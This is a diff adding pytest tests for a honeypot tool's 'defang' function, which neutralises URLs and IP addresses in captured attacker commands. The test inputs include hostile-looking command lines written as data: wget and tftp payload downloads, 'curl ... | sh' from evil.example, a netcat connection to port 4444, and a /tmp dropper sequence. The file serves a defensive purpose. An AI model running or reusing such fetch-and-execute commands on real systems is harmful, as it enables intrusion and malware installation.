@@ -1,0 +1,30 @@
+import pytest
+
+from honeylab.redact import defang
+
+
+@pytest.mark.parametrize(
+    ("text", "shown"),
+    [
+        ("wget http://198.51.100.20/x86", "wget hxxp://198.51.100[.]20/x86"),
+        ("curl -s https://evil.example/a.sh|sh", "curl -s hxxps://evil[.]example/a.sh|sh"),
+        ("wget HTTP://203.0.113.9:8080/b", "wget hxxp://203.0.113[.]9:8080/b"),
+        ("tftp -g -r x 203.0.113.9", "tftp -g -r x 203.0.113[.]9"),
+        ("nc 203.0.113.9:4444", "nc 203.0.113[.]9:4444"),
+        ("ping 2001:db8::42", "ping 2001[:]db8[:][:]42"),
+        ("wget http://[2001:db8::1]/x", "wget hxxp://[2001[:]db8[:][:]1]/x"),
+        ("ftp://198.51.100.1/a", "fxp://198.51.100[.]1/a"),
+        ("uname -a; echo 10:30:15", "uname -a; echo 10:30:15"),
+        ("cat /etc/os-release", "cat /etc/os-release"),
+    ],
+)
+def test_defang(text, shown):
+    assert defang(text) == shown
+
+
+def test_nothing_live_is_left():
+    from honeylab.patterns import IPV4, URL
+
+    text = "cd /tmp; wget http://198.51.100.20/x; tftp 203.0.113.9; curl https://a.example/b"
+    out = defang(text)
+    assert not URL.search(out) and not IPV4.search(out)
